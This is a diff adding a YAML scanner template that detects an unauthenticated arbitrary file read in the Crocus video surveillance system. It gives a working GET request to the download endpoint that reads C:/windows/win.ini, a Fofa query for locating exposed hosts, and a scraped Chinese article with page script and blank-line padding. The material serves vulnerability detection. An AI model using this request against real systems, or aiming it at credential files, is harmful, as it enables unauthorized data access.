@@ -1,0 +1,239 @@
+Id:
+VulnIde: 'vuln-Tss-1426-2'
+Name: '锐明Crocus系统 DOWNLOAD 任意文件读取漏洞复现'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/Service.do?Action=Download&Path=C:/windows/win.ini'
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      for 16-bit app support
+      [fonts]
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '7.5'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】锐明Crocus系统 DOWNLOAD 任意文件读取漏洞复现
+
+
+
+
+
+
+
+
+  知了安全团队 
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+  免责声明：本公众号提供的网络安全信息仅供参考，不构成专业建议。
+
+  作者不对任何由于使用本文信息而导致的直接或间接损害承担责任。如涉及侵权，请及时与我们联系，我们将尽快处理并删除相关内容。
+
+  产品描述
+
+
+
+  锐明Crocus 是一款先进的智能视频监控与分析平台，专为交通、物流、公共安全等领域设计。它集成了人工智能、大数据分析和云计算技术，能够实时监控并分析视频数据，提供精准的事件检测与预警功能。Crocus 支持多种智能分析场景，如驾驶员行为监测、车辆识别、交通流量统计等，帮助用户提升运营效率与安全管理水平。其模块化设计和开放接口便于与其他系统集成，适用于城市交通管理、车队运营、智慧园区等多种应用场景。
+
+  漏洞描述
+
+
+
+  锐明Crocus系统download接口存在任意文件读取漏洞。攻击者无需进行身份验证即可利用该漏洞读取系统中的重要文件，例如数据库配置文件、系统配置文件等。
+
+
+
+  搜索语法
+
+  Fofa
+
+  ：body=
+
+  "inp_verification"
+
+  漏洞复现
+
+  GET /Service.
+
+  do
+
+  ?Action=Download&Path=C:/windows/win.ini HTTP/1.1
+
+  Host: 
+
+  检测插件
+
+  66947e0e-81cd-4fa5-a928-e2ae71fda98d
+
+  插件分享
+
+  http://deans.wiki:3000/
+
+  #/
+
+
+
+  var first_sceen__time = (+new Date());
+  if ("" == 1 && document.getElementById('js_content')) {
+  document.getElementById('js_content').addEventListener("selectstart",function(e){ e.preventDefault(); });
+  }
+
+
+
+
+
+  预览时标签不可点
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+  微信扫一扫
+  关注该公众号
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+  继续滑动看下一个
+  【判定依据】响应体出现 `for 16-bit app support`、`[fonts]`（Windows win.ini 段标记）——文件内容被读出来了，是硬证据。
+  【已知边界】只读不写、无副作用；目标对路径做了规范化/WAF 拦截时不命中；若请求的文件名与特征不匹配（例如实际读的是别的文件），请按目标文件补 Content。
+  【语料来源】xsssql（xsssql/aid-66011）
+Solution: |-
+  对文件路径参数做白名单校验并规范化（拒绝 `..`）；不要用用户输入直接拼接文件路径；Web 进程以最小权限运行、限制可读目录。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'http://deans.wiki:3000/'
+PocType: yaml
+PocNum: 1
+Hash: ""
